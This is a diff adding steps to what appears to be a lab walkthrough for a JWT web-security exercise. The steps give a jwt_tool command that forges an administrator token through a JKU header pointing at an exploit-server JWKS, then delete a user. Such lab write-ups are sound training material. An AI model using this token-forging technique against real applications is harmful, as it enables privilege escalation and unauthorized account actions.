@@ -145,6 +145,12 @@ You can log in to your own account using the following credentials: `wiener:pete
         jwt_tool.py -r request.txt
         ```
         Observe the decoded token values.
+    5. Run 
+        ```sh
+        jwt_tool.py -r request.txt -I -pc sub -pv administrator -X s -ju 'https://exploit-0a030096036f1a8c824b2a09019700d6.exploit-server.net/jwk.json' -v -hc kid -hv 'jwt_tool'
+        ```
+    6. Go to exploit server and paste the JWKS to the exploit server. Also change the *Content-Type* from text/html to application/json.
+    7. Run the last command again and go delete carlos.
 
 </details>
 
